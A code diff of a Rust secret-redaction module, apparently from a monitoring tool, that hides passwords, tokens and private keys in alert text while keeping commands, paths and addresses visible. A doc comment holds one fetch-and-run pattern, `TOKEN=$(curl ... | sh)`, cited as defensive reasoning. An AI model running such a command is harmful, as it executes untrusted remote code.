@@ -3,14 +3,20 @@
 //! Lines of a changed file and command lines go into alerts, and from there
 //! to the server and perhaps to a chat. What looks like a secret is replaced
 //! by "[hidden]". It is a guess by names and shapes: it hides some harmless
-//! text, and a password that nothing marks as one stays. A command is never
-//! hidden for standing where a secret would (`TOKEN=$(curl ... | sh)`): that
-//! would be a place to hide one.
+//! text, and a password that nothing marks as one stays. What looks like a
+//! command, a path or an address is never hidden for standing where a secret
+//! would (`TOKEN=$(curl ... | sh)`): that would be a place to hide one.
 
 /// What stands in for a secret.
 pub const HIDDEN: &str = "[hidden]";
 /// Characters of one line that are looked at. The rest is not shown.
 const MAX_LINE: usize = 4000;
+/// Lines that end in a backslash are looked at together with the next, up to
+/// about this many characters.
+const MAX_JOINED: usize = 4000;
+
+/// From one byte of a text to another.
+type Range = (usize, usize);
 
 /// How a file is written, as far as that decides what a secret looks like.
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
@@ -27,60 +33,64 @@ pub enum Style {
 
 /// The lines of a text without their secrets, one for one.
 pub fn lines<'a>(text: impl Iterator<Item = &'a str>, style: Style) -> Vec<String> {
-    let (mut in_key, mut named) = (false, false);
-    text.map(|l| {
-        let l: String = l.chars().take(MAX_LINE).collect();
-        let private = |edge: &str| l.find(edge).is_some_and(|i| l[i..].contains("PRIVATE KEY"));
-        if private("-----BEGIN ") {
-            in_key = !private("-----END ");
-            return match l.find("-----BEGIN ") {
-                Some(i) => format!("{}{}", line(&l[..i], style), HIDDEN),
-                None => HIDDEN.into(),
-            };
+    let l: Vec<String> = text.map(|l| l.chars().take(MAX_LINE).collect()).collect();
+    let mut hide: Vec<Vec<Range>> = vec![Vec::new(); l.len()];
+    let mut i = 0;
+    while i < l.len() {
+        let (mut n, mut size) = (1, l[i].len());
+        while l[i + n - 1].ends_with('\\') && i + n < l.len() && size < MAX_JOINED {
+            size += l[i + n].len();
+            n += 1;
         }
-        if in_key {
-            in_key = !private("-----END ");
-            return HIDDEN.into();
-        }
-        // <key>PASSWORD</key> and, on the next line, <string>...</string>
-        let value_of_named = std::mem::take(&mut named);
-        if value_of_named && l.trim_start().starts_with("<string>") {
-            let start = l.find("<string>").map_or(0, |i| i + 8);
-            let end = l[start..].find("</string>").map_or(l.len(), |i| start + i);
-            return format!("{}{}{}", &l[..start], HIDDEN, &l[end..]);
-        }
-        named = l
-            .trim()
-            .strip_prefix("<key>")
-            .and_then(|k| k.strip_suffix("</key>"))
-            .is_some_and(secret_name);
-        line(&l, style)
-    })
-    .collect()
+        let of = &l[i..i + n];
+        // (The backslash separates words, as the end of the line does.)
+        let joined: Vec<String> = of
+            .iter()
+            .enumerate()
+            .map(|(k, l)| match l.strip_suffix('\\') {
+                Some(rest) if k + 1 < n => format!("{} ", rest),
+                _ => l.clone(),
+            })
+            .collect();
+        let found = secrets(&joined.join("\n"), style);
+        spread(of, &found, &mut hide[i..i + n]);
+        i += n;
+    }
+    private_keys(&l, &mut hide);
+    block_values(&l, &mut hide);
+    if l.iter().any(|l| l.contains("<string>")) {
+        let mut found = Vec::new();
+        property_list(&l.join("\n"), &mut found);
+        spread(&l, &found, &mut hide);
+    }
+    l.iter().zip(hide).map(|(l, h)| without(l, h)).collect()
 }
 
 /// A command line without its secrets.
 pub fn command(cmdline: &str) -> String {
     let l: String = cmdline.chars().take(MAX_LINE).collect();
-    line(&l, Style::Plain)
+    let found = secrets(&l, Style::Plain);
+    without(&l, found)
 }
 
-fn line(l: &str, style: Style) -> String {
-    let mut hide: Vec<(usize, usize)> = Vec::new();
-    if style == Style::Accounts {
-        // x, * and ! stand for "no password here".
-        let mut f = l.splitn(3, ':');
-        if let (Some(name), Some(pw), Some(_)) = (f.next(), f.next(), f.next()) {
-            if pw.chars().any(|c| !matches!(c, 'x' | '*' | '!')) {
-                hide.push((name.len() + 1, name.len() + 1 + pw.len()));
+/// Ranges of a text that `lines` make up, one below the other, as ranges of
+/// each line.
+fn spread(lines: &[String], found: &[Range], hide: &mut [Vec<Range>]) {
+    let mut start = 0;
+    for (l, hide) in lines.iter().zip(hide) {
+        let end = start + l.len();
+        for (a, b) in found.iter().filter(|(a, b)| *a < end && *b > start) {
+            let (a, b) = (a.max(&start) - start, b.min(&end) - start);
+            let blank = l[a..b].len() - l[a..b].trim_start().len();
+            if !l[a..b].trim().is_empty() {
+                hide.push((a + blank, b));
             }
         }
-    } else {
-        named_values(l, style, &mut hide);
+        start = end + 1;
     }
-    in_addresses(l, &mut hide);
-    in_commands(l, &mut hide);
-    by_shape(l, &mut hide);
+}
+
+fn without(l: &str, mut hide: Vec<Range>) -> String {
     hide.retain(|(a, b)| a < b);
     hide.sort_unstable();
     let mut out = String::new();
@@ -94,6 +104,137 @@ fn line(l: &str, style: Style) -> String {
     }
     out.push_str(&l[at..]);
     out
+}
+
+/// Where the secrets of one line are.
+fn secrets(l: &str, style: Style) -> Vec<Range> {
+    let mut hide = Vec::new();
+    match style {
+        Style::Accounts => {
+            // x, * and ! stand for "no password here".
+            let mut f = l.splitn(3, ':');
+            if let (Some(name), Some(pw), Some(_)) = (f.next(), f.next(), f.next()) {
+                if pw.chars().any(|c| !matches!(c, 'x' | '*' | '!')) {
+                    hide.push((name.len() + 1, name.len() + 1 + pw.len()));
+                }
+            }
+        }
+        // (Names such as PASSWD are tags and aliases there.)
+        Style::Sudoers => {}
+        Style::Plain | Style::Pam => named_values(l, style, &mut hide),
+    }
+    in_addresses(l, &mut hide);
+    in_commands(l, 0, &mut hide);
+    by_shape(l, &mut hide);
+    hide
+}
+
+/// Private keys, in one line or many. Only what can be part of a key: a line
+/// that says "BEGIN PRIVATE KEY" must not hide what stands below it.
+fn private_keys(l: &[String], hide: &mut [Vec<Range>]) {
+    let of_key = |c: char| c.is_ascii_alphanumeric() || matches!(c, '+' | '/' | '=');
+    let begins = |l: &str| {
+        let i = l.find("-----BEGIN ")?;
+        let end = l[i..].find("PRIVATE KEY-----")? + i + 16;
+        Some((i, end))
+    };
+    let mut inside = false;
+    for (l, hide) in l.iter().zip(hide) {
+        if let Some((from, end)) = begins(l) {
+            // `\n` stands for a new line where the key is in one.
+            let mut to = l[end..]
+                .find(|c: char| !of_key(c) && c != '\\')
+                .map_or(l.len(), |e| end + e);
+            if l[to..].starts_with("-----END ") {
+                to = l[to + 9..]
+                    .find("-----")
+                    .map_or(l.len(), |e| to + 9 + e + 5);
+            }
+            hide.push((from, to));
+            inside = l[end..].trim_matches(['"', '\'', '\\', 'n']).is_empty();
+            continue;
+        }
+        if !inside {
+            continue;
+        }
+        let t = l.trim_matches(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | '#' | ','));
+        let header = ["Proc-Type:", "DEK-Info:", "Comment:", "PuTTY-"];
+        let last = t.starts_with("-----END ");
+        let words = t.chars().all(|c| c.is_ascii_lowercase());
+        inside = !last
+            && (t.is_empty()
+                || header.iter().any(|h| t.starts_with(h))
+                || (t.trim_end_matches("\\n").chars().all(of_key) && !words && !is_path(t)));
+        if inside || last {
+            hide.push((0, l.len()));
+        }
+    }
+}
+
+/// YAML: `password: |` and the value in the lines below, further in.
+fn block_values(l: &[String], hide: &mut [Vec<Range>]) {
+    let depth = |l: &str| l.len() - l.trim_start().len();
+    let mut below = None;
+    for (l, hide) in l.iter().zip(hide) {
+        if l.trim().is_empty() {
+            continue;
+        }
+        if below.is_some_and(|d| depth(l) > d) {
+            if !is_command(l.trim()) {
+                hide.push((depth(l), l.len()));
+            }
+            continue;
+        }
+        below = l
+            .split_once(':')
+            .filter(|(_, v)| matches!(v.trim(), "|" | ">" | "|-" | ">-" | "|+" | ">+"))
+            .map(|(name, _)| {
+                name.trim_start_matches([' ', '-'])
+                    .trim_matches(['"', '\''])
+            })
+            .filter(|name| secret_name(name))
+            .map(|_| depth(l));
+    }
+}
+
+/// Property lists of macOS: `<key>PASSWORD</key>` with its `<string>`, and an
+/// array with one `<string>` for each argument of a command.
+fn property_list(text: &str, hide: &mut Vec<Range>) {
+    let mut args: Vec<Range> = Vec::new();
+    let mut named = false;
+    let mut at = 0;
+    while let Some(i) = text[at..].find('<').map(|i| at + i) {
+        let gap = !text[at..i].trim().is_empty();
+        let tag = ["key", "string"]
+            .into_iter()
+            .find(|t| text[i + 1..].starts_with(t) && text[i + 1 + t.len()..].starts_with('>'));
+        let Some(tag) = tag else {
+            in_words(text, &std::mem::take(&mut args), hide);
+            named = false;
+            at = i + 1;
+            continue;
+        };
+        let from = i + tag.len() + 2;
+        let close = format!("</{}>", tag);
+        let to = text[from..].find(&close).map_or(text.len(), |e| from + e);
+        let of = (from, to);
+        if tag == "key" || gap {
+            in_words(text, &std::mem::take(&mut args), hide);
+        }
+        if tag == "key" {
+            named = secret_name(text[from..to].trim());
+        } else {
+            if std::mem::take(&mut named) && !gap {
+                hide_value(text, of, hide);
+            }
+            args.push(of);
+            let mut inner = Vec::new();
+            in_commands(&text[from..to], 0, &mut inner);
+            hide.extend(inner.iter().map(|(a, b)| (from + a, from + b)));
+        }
+        at = (to + close.len()).min(text.len());
+    }
+    in_words(text, &args, hide);
 }
 
 /// The parts of a name: DB_PASSWORD, dbPassword and db-password alike.
@@ -170,6 +311,7 @@ fn secret_name(name: &str) -> bool {
         "provider",
         "service",
         "socket",
+        "sock",
         "port",
     ];
     const SECRET: &[&str] = &[
@@ -220,16 +362,49 @@ fn secret_name(name: &str) -> bool {
         "routing",
         "integration",
     ];
-    let w = words(name);
-    if w.last().is_none_or(|l| ABOUT.contains(&l.as_str())) || w == ["load", "credential"] {
+    /// Of words written together: DBPASS, bindpw, authtok, MYSQLPASSWORD1.
+    const ENDS: &[&str] = &[
+        "password",
+        "passwd",
+        "passphrase",
+        "secret",
+        "token",
+        "pass",
+        "pw",
+        "pwd",
+        "authtok",
+        "apikey",
+        "creds",
+    ];
+    const OTHERS: &[&str] = &[
+        "nopasswd",
+        "pwd",
+        "oldpwd",
+        "bypass",
+        "compass",
+        "encompass",
+        "trespass",
+        "surpass",
+        "overpass",
+        "underpass",
+    ];
+    let w: Vec<String> = words(name)
+        .into_iter()
+        .map(|w| {
+            let t = w.trim_end_matches(|c: char| c.is_ascii_digit());
+            if t.is_empty() {
+                w
+            } else {
+                t.to_string()
+            }
+        })
+        .collect();
+    if w.last().is_none_or(|l| ABOUT.contains(&l.as_str()))
+        || (w[0] == "load" && w.get(1).is_some_and(|w| w == "credential"))
+    {
         return false;
     }
-    let ends = |w: &str| {
-        w != "nopasswd"
-            && ["password", "passwd", "passphrase", "secret", "token"]
-                .iter()
-                .any(|s| w.ends_with(s))
-    };
+    let ends = |w: &str| !OTHERS.contains(&w) && ENDS.iter().any(|s| w.ends_with(s));
     w.iter().any(|w| SECRET.contains(&w.as_str()) || ends(w))
         // PWD alone is the working directory.
         || (w.len() > 1 && w[0] != "old" && w.iter().any(|w| w == "pwd"))
@@ -237,15 +412,15 @@ fn secret_name(name: &str) -> bool {
             .any(|p| p[1] == "key" && KEYS.contains(&p[0].as_str()))
 }
 
-/// Is this value no secret, whatever it is called? A switch, a variable's
-/// name, or a command.
+/// Is this value no secret, whatever it is called? A switch, or a variable's
+/// name.
 fn harmless(v: &str) -> bool {
     const WORDS: &[&str] = &[
         "", "yes", "no", "true", "false", "on", "off", "none", "null", "nil", "required",
-        "optional", "enabled", "disabled", "default", "{", "[", "|", ">",
+        "optional", "enabled", "disabled", "default", "{", "[", "|", ">", "|-", ">-", "|+", ">+",
     ];
     let v = v.trim().trim_end_matches([',', ';']);
-    if WORDS.contains(&v.to_ascii_lowercase().as_str()) || runs_a_command(v) {
+    if WORDS.contains(&v.to_ascii_lowercase().as_str()) {
         return true;
     }
     let name = v
@@ -260,28 +435,145 @@ fn harmless(v: &str) -> bool {
     })
 }
 
-fn runs_a_command(v: &str) -> bool {
-    v.contains("$(") || v.contains('`') || v.contains("<(")
+/// A place in the file system, as far as that can be told from its beginning.
+fn is_path(w: &str) -> bool {
+    const TOP: &[&str] = &[
+        "bin",
+        "boot",
+        "data",
+        "dev",
+        "etc",
+        "home",
+        "lib",
+        "lib32",
+        "lib64",
+        "media",
+        "mnt",
+        "nix",
+        "opt",
+        "private",
+        "proc",
+        "root",
+        "run",
+        "sbin",
+        "snap",
+        "srv",
+        "sys",
+        "tmp",
+        "usr",
+        "var",
+        "Applications",
+        "Library",
+        "System",
+        "Users",
+        "Volumes",
+    ];
+    let c = w.as_bytes();
+    let drive = c.len() > 2 && c[0].is_ascii_alphabetic() && c[1] == b':' && c[2] == b'\\';
+    drive
+        || ["~/", "./", "../", "\\\\"].iter().any(|p| w.starts_with(p))
+        || w.strip_prefix('/')
+            .is_some_and(|r| TOP.contains(&r.split('/').next().unwrap_or("")))
+}
+
+/// Does this do something, or say where to? Then the reader has to see it.
+fn is_command(v: &str) -> bool {
+    // (Its end may stand behind the first blank, where the value ends.)
+    let runs = |open: &str| {
+        v.match_indices(open).any(|(i, _)| {
+            let first = v[i + open.len()..].trim_start().chars().next();
+            first.is_some_and(|c| c.is_ascii_lowercase() || matches!(c, '/' | '.' | '~' | '$'))
+        })
+    };
+    if v.contains("://") || runs("$(") || runs("<(") || runs("`") {
+        return true;
+    }
+    let of_shell =
+        |c: char| c.is_whitespace() || matches!(c, ';' | '|' | '&' | '<' | '>' | '(' | '"' | '\'');
+    let words: Vec<&str> = v.split(of_shell).filter(|w| !w.is_empty()).collect();
+    let address = |w: &str| {
+        let host = w.split([':', '/']).next().unwrap_or("");
+        host.parse::<std::net::Ipv4Addr>().is_ok()
+    };
+    let program = |w: &str| {
+        w.starts_with(|c: char| c.is_ascii_lowercase())
+            && w.chars()
+                .all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.' | '+'))
+    };
+    let several = v.trim().contains(char::is_whitespace);
+    words.iter().any(|w| is_path(w) || address(w))
+        || (several && v.contains(['|', ';']))
+        || (words.len() > 1
+            && program(words[0])
+            && words[1..].iter().any(|w| w.starts_with('-') && w.len() > 1))
+}
+
+/// Hide a value, unless that would hide something else than a secret.
+fn hide_value(l: &str, (a, b): Range, hide: &mut Vec<Range>) {
+    if a < b && !harmless(&l[a..b]) && !is_command(&l[a..b]) {
+        hide.push((a, b));
+    }
+}
+
+/// Where the quote that opens at `from` is closed.
+fn closing(l: &str, from: usize) -> Option<usize> {
+    let mut c = l[from..].char_indices();
+    let (_, q) = c.next()?;
+    let mut escaped = false;
+    for (i, c) in c {
+        if c == q && !escaped {
+            return Some(from + i);
+        }
+        escaped = q == '"' && c == '\\' && !escaped;
+    }
+    None
+}
+
+/// The parts of a line in quotes: where each opens and closes. The one in
+/// "it's" does neither.
+fn quotes(l: &str) -> Vec<Range> {
+    let mut out: Vec<Range> = Vec::new();
+    let (mut word, mut last) = (0, None);
+    let mut unclosed = Vec::new();
+    for (i, c) in l.char_indices() {
+        if out.last().is_some_and(|(_, end)| i <= *end) {
+            last = Some(c);
+            continue;
+        }
+        if matches!(c, '"' | '\'') && last != Some('\\') && !unclosed.contains(&c) {
+            let opens = last.is_none_or(|p: char| !p.is_alphanumeric());
+            // (`-p'my password'`)
+            if opens || l[word..].starts_with('-') {
+                match closing(l, i) {
+                    Some(end) => out.push((i, end)),
+                    None => unclosed.push(c),
+                }
+            }
+        }
+        if splits(c) {
+            word = i + c.len_utf8();
+        }
+        last = Some(c);
+    }
+    out
+}
+
+/// Between two words of a command line.
+fn splits(c: char) -> bool {
+    c.is_whitespace() || matches!(c, ';' | '|' | '&' | '(' | ')')
 }
 
 /// Where the value that starts at `from` ends, and where it starts without
 /// its quote. `whole`: it goes on to the end of the line.
-fn value(l: &str, from: usize, whole: bool) -> (usize, usize) {
+fn value(l: &str, from: usize, whole: bool) -> Range {
     let rest = &l[from..];
-    if let Some(q) = rest.chars().next().filter(|c| matches!(c, '"' | '\'')) {
-        let mut escaped = false;
-        for (i, c) in rest.char_indices().skip(1) {
-            if c == q && !escaped {
-                return (from + 1, from + i);
-            }
-            escaped = c == '\\' && !escaped;
-        }
-        return (from + 1, l.len());
+    if rest.starts_with(['"', '\'']) {
+        return (from + 1, closing(l, from).unwrap_or(l.len()));
     }
     let end = if whole {
         rest.trim_end().trim_end_matches([',', '"', '\'']).len()
     } else {
-        rest.find(|c: char| c.is_whitespace() || matches!(c, ';' | '&' | '|' | '"' | '\'' | '<'))
+        rest.find(|c: char| c.is_whitespace() || matches!(c, ';' | '&' | '|' | '<'))
             .unwrap_or(rest.len())
     };
     (from, from + end)
@@ -289,11 +581,13 @@ fn value(l: &str, from: usize, whole: bool) -> (usize, usize) {
 
 /// `NAME=value`, `name: value`, `"name": "value"`, `<name>value</name>` and,
 /// at the start of a line, `name value`.
-fn named_values(l: &str, style: Style, hide: &mut Vec<(usize, usize)>) {
+fn named_values(l: &str, style: Style, hide: &mut Vec<Range>) {
     let part = |c: char| c.is_alphanumeric() || matches!(c, '_' | '-' | '.');
+    let quoted = quotes(l);
     for (i, sep) in l.match_indices(['=', ':', '>']) {
         let sep = sep.chars().next().unwrap_or('=');
-        if sep == ':' && (style == Style::Sudoers || l[i..].starts_with("://")) {
+        let seen = hide.last().is_some_and(|(_, end)| i < *end);
+        if seen || (sep == ':' && l[i..].starts_with("://")) {
             continue;
         }
         // Back over `+=`, `:=`, blanks and a closing quote to the name.
@@ -321,9 +615,7 @@ fn named_values(l: &str, style: Style, hide: &mut Vec<(usize, usize)>) {
             if l[..start].ends_with('<') {
                 let from = i + 1;
                 let end = l[from..].find('<').map_or(l.len(), |e| from + e);
-                if !harmless(&l[from..end]) {
-                    hide.push((from, end));
-                }
+                hide_value(l, (from, end), hide);
             }
             continue;
         }
@@ -332,37 +624,84 @@ fn named_values(l: &str, style: Style, hide: &mut Vec<(usize, usize)>) {
         let blanks = l[from..].len() - l[from..].trim_start_matches([' ', '\t']).len();
         // The first thing on its line, as in a settings file: all of the rest
         // is the value. `NAME= command` in a script is not one.
-        let first = l[..start]
-            .trim_matches([' ', '\t', '"', '\'', '-'])
-            .is_empty();
+        let ahead = &l[..start];
+        let ahead = &ahead[ahead.rfind('\n').map_or(0, |n| n + 1)..];
+        let first = ahead.trim_matches([' ', '\t', '"', '\'', '-']).is_empty();
         if spaced && sep == ':' && !first {
             continue;
         }
         let header = words(name)
             .iter()
             .any(|w| w == "authorization" || w == "cookie");
-        let whole = first && (sep == ':' || spaced);
         from += blanks;
-        let (a, mut b) = value(l, from, whole);
-        if header {
-            // `Authorization: Bearer ...`, up to the quote it is in.
-            b = l[a..].find(['"', '\'']).map_or(l.len(), |q| a + q);
+        // The quotes all of it is in, as in `-H "Cookie: a=b"`.
+        let outer = quoted[..quoted.partition_point(|(a, _)| *a < start)]
+            .last()
+            .filter(|(_, b)| *b > i)
+            .copied();
+        let whole = first && (sep == ':' || spaced);
+        let word = value(l, from, whole && outer.is_none());
+        let word = (word.0, word.1.min(outer.map_or(l.len(), |o| o.1)));
+        if l[from..].starts_with(['"', '\'']) {
+            hide_value(l, word, hide);
+            continue;
         }
-        if a < b && !harmless(&l[a..b]) {
-            hide.push((a, b));
-        }
+        // `"NAME=several words"`. (Of a script in quotes only the word.)
+        let script = |open: usize| {
+            let last = l[..open].split_whitespace().last().unwrap_or("");
+            matches!(last, "-c" | "-lc" | "-ec" | "-xc" | "/c" | "/C" | "eval")
+                || last.eq_ignore_ascii_case("-command")
+        };
+        let more = match outer {
+            Some((open, close)) if header || (open + 1 == start && !script(open)) => {
+                Some((from, close))
+            }
+            None if header && first => Some((from, l.len())),
+            // `Environment=PASSWORD=a&b;c`, and `PASSWORD=a&b;c` alone.
+            None if !whole => {
+                let end = l[from..]
+                    .find(char::is_whitespace)
+                    .map_or(l.len(), |e| from + e);
+                let rest = l.get(word.1 + 1..end).unwrap_or("");
+                let unit = ahead.trim_start().starts_with("Environment=");
+                let odd = end == l.len() && !rest.chars().all(|c| c.is_ascii_lowercase());
+                (unit || (first && odd)).then_some((from, end))
+            }
+            _ => None,
+        };
+        let all = more.filter(|(a, b)| a < b && !is_command(&l[*a..*b]));
+        hide_value(l, all.unwrap_or(word), hide);
     }
     if style == Style::Plain {
-        let at = l.len() - l.trim_start().len();
-        if let Some((name, rest)) = l[at..].split_once([' ', '\t']) {
+        let mut at = 0;
+        for l1 in l.split('\n') {
+            let start = at + l1.len() - l1.trim_start().len();
+            let end = at + l1.len();
+            at = end + 1;
+            let Some((name, rest)) = l[start..end].split_once([' ', '\t']) else {
+                continue;
+            };
             // `passwd bob` and `pass show mail` are commands.
-            let command = matches!(name, "passwd" | "pass" | "auth");
+            const COMMANDS: &[&str] = &[
+                "pass",
+                "auth",
+                "sshpass",
+                "passwd",
+                "chpasswd",
+                "gpasswd",
+                "kpasswd",
+                "htpasswd",
+                "mkpasswd",
+                "smbpasswd",
+                "vncpasswd",
+                "ldappasswd",
+            ];
+            let command = COMMANDS.contains(&name);
             if name.chars().all(part) && !command && secret_name(name) {
-                let from = l.len() - rest.trim_start().len();
-                let (a, b) = value(l, from, true);
-                let taken = l[from..].starts_with(['=', ':']);
-                if !taken && !harmless(&l[a..b.max(a)]) {
-                    hide.push((a, b));
+                let from = end - rest.trim_start().len();
+                if !l[from..end].starts_with(['=', ':']) {
+                    let (a, b) = value(&l[..end], from, true);
+                    hide_value(l, (a, b.max(a)), hide);
                 }
             }
         }
@@ -370,7 +709,7 @@ fn named_values(l: &str, style: Style, hide: &mut Vec<(usize, usize)>) {
 }
 
 /// `https://user:password@host`
-fn in_addresses(l: &str, hide: &mut Vec<(usize, usize)>) {
+fn in_addresses(l: &str, hide: &mut Vec<Range>) {
     for (i, _) in l.match_indices("://") {
         let from = i + 3;
         let end = l[from..]
@@ -380,7 +719,7 @@ fn in_addresses(l: &str, hide: &mut Vec<(usize, usize)>) {
             continue;
         };
         if let Some(colon) = l[from..at].find(':').map(|c| from + c + 1) {
-            if !harmless(&l[colon..at]) {
+            if colon < at && !harmless(&l[colon..at]) {
                 hide.push((colon, at));
             }
         }
@@ -388,23 +727,21 @@ fn in_addresses(l: &str, hide: &mut Vec<(usize, usize)>) {
 }
 
 /// The words of a command line, with where they are. Quotes stay on.
-fn shell_words(l: &str) -> Vec<(usize, usize)> {
+fn shell_words(l: &str) -> Vec<Range> {
     let mut out = Vec::new();
-    let (mut start, mut quote) = (None, None);
+    let quoted = quotes(l);
+    let (mut start, mut q) = (None, 0);
     for (i, c) in l.char_indices() {
-        let ends =
-            quote.is_none() && (c.is_whitespace() || matches!(c, ';' | '|' | '&' | '(' | ')'));
-        if ends {
+        while quoted.get(q).is_some_and(|(_, end)| *end < i) {
+            q += 1;
+        }
+        let inside = quoted.get(q).is_some_and(|(open, _)| *open <= i);
+        if !inside && splits(c) {
             if let Some(s) = start.take() {
                 out.push((s, i));
             }
-            continue;
-        }
-        start.get_or_insert(i);
-        match quote {
-            Some(q) if q == c => quote = None,
-            None if matches!(c, '"' | '\'') => quote = Some(c),
-            _ => {}
+        } else {
+            start.get_or_insert(i);
         }
     }
     if let Some(s) = start {
@@ -414,7 +751,7 @@ fn shell_words(l: &str) -> Vec<(usize, usize)> {
 }
 
 /// Without the quotes around a word.
-fn bare(l: &str, (a, b): (usize, usize)) -> (usize, usize) {
+fn bare(l: &str, (a, b): Range) -> Range {
     let w = &l[a..b];
     let q = w.chars().next().filter(|c| matches!(c, '"' | '\''));
     match q {
@@ -424,74 +761,150 @@ fn bare(l: &str, (a, b): (usize, usize)) -> (usize, usize) {
     }
 }
 
-/// Secrets that commands take as arguments.
-fn in_commands(l: &str, hide: &mut Vec<(usize, usize)>) {
+/// Secrets that commands take as arguments, also those of a command in quotes
+/// (`sh -c "..."`).
+fn in_commands(l: &str, depth: u8, hide: &mut Vec<Range>) {
     let words = shell_words(l);
-    let text = |w: &(usize, usize)| {
+    in_words(l, &words, hide);
+    if depth > 2 {
+        return;
+    }
+    // (Also behind a name: `command="..."` of an SSH key.)
+    for (open, b) in quotes(l) {
+        let a = open + 1;
+        if l[a..b].contains(char::is_whitespace) {
+            let mut inner = Vec::new();
+            in_commands(&l[a..b], depth + 1, &mut inner);
+            hide.extend(inner.iter().map(|(c, d)| (a + c, a + d)));
+        }
+    }
+}
+
+/// Programs and the option whose argument is a password.
+const OPTIONS: &[(&[&str], &str)] = &[
+    (&["sshpass", "useradd", "usermod"], "-p"),
+    (&["mongo", "mongosh", "mongodump", "mongorestore"], "-p"),
+    (&["redis-cli"], "-a"),
+    (
+        &[
+            "ldapsearch",
+            "ldapmodify",
+            "ldapadd",
+            "ldapdelete",
+            "ldapwhoami",
+            "ldappasswd",
+        ],
+        "-w",
+    ),
+    (&["ldappasswd"], "-s"),
+    (
+        &["ipmitool", "mosquitto_pub", "mosquitto_sub", "zip", "unzip"],
+        "-P",
+    ),
+    (&["snmpget", "snmpset", "snmpwalk"], "-A"),
+    (&["snmpget", "snmpset", "snmpwalk"], "-X"),
+    (&["schtasks", "schtasks.exe"], "/rp"),
+];
+/// Programs that take it right behind `-p`.
+const ATTACHED: &[&str] = &[
+    "mysql",
+    "mysqldump",
+    "mysqladmin",
+    "mariadb",
+    "mariadb-dump",
+    "mariadb-admin",
+    "sshpass",
+    "7z",
+    "7za",
+    "rar",
+    "unrar",
+];
+
+/// The same for a command whose words are known.
+fn in_words(l: &str, words: &[Range], hide: &mut Vec<Range>) {
+    let text = |w: &Range| {
         let (a, b) = bare(l, *w);
         &l[a..b]
     };
-    let runs = |names: &[&str]| {
-        words
-            .iter()
-            .any(|w| names.contains(&crate::util::basename(text(w))))
-    };
-    let mysql = runs(&[
-        "mysql",
-        "mysqldump",
-        "mysqladmin",
-        "mariadb",
-        "mariadb-dump",
-        "mariadb-admin",
-    ]);
-    let sshpass = runs(&["sshpass"]);
-    let next_is_secret: &[&str] = if sshpass || runs(&["useradd", "usermod"]) {
-        &["-p"]
-    } else if runs(&["redis-cli"]) {
-        &["-a"]
-    } else if runs(&[
-        "ldapsearch",
-        "ldapmodify",
-        "ldapadd",
-        "ldapdelete",
-        "ldapwhoami",
-    ]) {
-        &["-w"]
+    let programs: Vec<&str> = words
+        .iter()
+        .map(|w| crate::util::basename(text(w)))
+        .collect();
+    let runs = |names: &[&str]| programs.iter().any(|p| names.contains(p));
+    let mut options: Vec<&str> = OPTIONS
+        .iter()
+        .filter(|(names, _)| runs(names))
+        .map(|(_, o)| *o)
+        .collect();
+    if runs(&["docker", "podman", "nerdctl", "helm", "oras"]) && runs(&["login"]) {
+        options.push("-p");
+    }
+    let attached = runs(ATTACHED);
+    // `name:password` or the like as the argument of `-u`.
+    let account = if runs(&["curl", "wget"]) {
+        Some((':', ["-u", "-U", "--user", "--proxy-user"]))
+    } else if runs(&["smbclient", "rpcclient", "smbmap", "net"]) {
+        Some(('%', ["-U", "-U", "--user", "--user"]))
+    } else if runs(&["lftp"]) {
+        Some((',', ["-u", "-u", "--user", "--user"]))
     } else {
-        &[]
-    };
-    let (curl, smb) = (runs(&["curl", "wget"]), runs(&["smbclient", "rpcclient"]));
-    let push = |hide: &mut Vec<(usize, usize)>, a: usize, b: usize| {
-        if a < b && !harmless(&l[a..b]) {
-            hide.push((a, b));
-        }
+        None
     };
     for (n, w) in words.iter().enumerate() {
         let (a, b) = bare(l, *w);
         let word = &l[a..b];
+        if attached && word.len() > 2 && word.starts_with("-p") {
+            hide_value(l, (a + 2, b), hide);
+        }
         let next = words.get(n + 1).map(|w| bare(l, *w));
-        if (mysql || sshpass) && word.len() > 2 && word.starts_with("-p") {
-            push(hide, a + 2, b);
+        if let Some((at, names)) = account {
+            // `-u name:pw`, `-su name:pw`, `-uname:pw`, `--user=name:pw`
+            let short = word
+                .strip_prefix('-')
+                .filter(|o| !o.starts_with('-'))
+                .and_then(|o| {
+                    let letters = o.find(|c: char| !c.is_ascii_alphabetic());
+                    let letters = &o[..letters.unwrap_or(o.len())];
+                    letters.find(|c| names.iter().any(|n| n.len() == 2 && n.ends_with(c)))
+                });
+            let long = names
+                .iter()
+                .find(|n| n.len() > 2 && word.starts_with(**n))
+                .map(|n| &word[n.len()..]);
+            let of = match (short, long) {
+                (Some(i), _) if i + 2 < word.len() => Some((a + i + 2, b)),
+                (Some(_), _) | (_, Some("")) => next,
+                (_, Some(v)) if v.starts_with('=') => Some((b - v.len() + 1, b)),
+                _ => None,
+            };
+            if let Some((c, d)) = of {
+                if let Some(i) = l[c..d].find(at) {
+                    hide_value(l, (c + i + 1, d), hide);
+                }
+            }
         }
         let Some((c, d)) = next else { break };
-        // `--password secret`. (`--password=secret` is a named value.)
-        let long = word.strip_prefix("--").filter(|o| !o.contains('='));
-        if next_is_secret.contains(&word)
-            || (long.is_some_and(secret_name) && !l[c..d].starts_with('-'))
+        // `--password secret`, `-Password secret`. (`--password=secret` is a
+        // named value.)
+        let named = word
+            .strip_prefix('-')
+            .map(|o| o.trim_start_matches('-'))
+            .filter(|o| o.len() > 3 && !o.contains('='));
+        if options
+            .iter()
+            .any(|o| o.eq_ignore_ascii_case(word) && (o.starts_with('/') || *o == word))
+            || (named.is_some_and(secret_name) && !l[c..d].starts_with('-'))
         {
-            push(hide, c, d);
-        }
-        // `-u name:password`, `-U name%password`
-        let split = match word {
-            "-u" | "--user" | "--proxy-user" | "-U" if curl => Some(':'),
-            "-U" | "--user" if smb => Some('%'),
-            _ => None,
-        };
-        if let Some(at) = split.and_then(|s| l[c..d].find(s)) {
-            push(hide, c + at + 1, d);
+            hide_value(l, (c, d), hide);
         }
         if word.eq_ignore_ascii_case("bearer") && d - c >= 8 {
-            push(hide, c, d);
+            hide_value(l, (c, d), hide);
+        }
+        if word.eq_ignore_ascii_case("ConvertTo-SecureString") {
+            let secret = words[n + 1..].iter().find(|w| !text(w).starts_with('-'));
+            if let Some(w) = secret {
+                hide_value(l, bare(l, *w), hide);
+            }
         }
     }
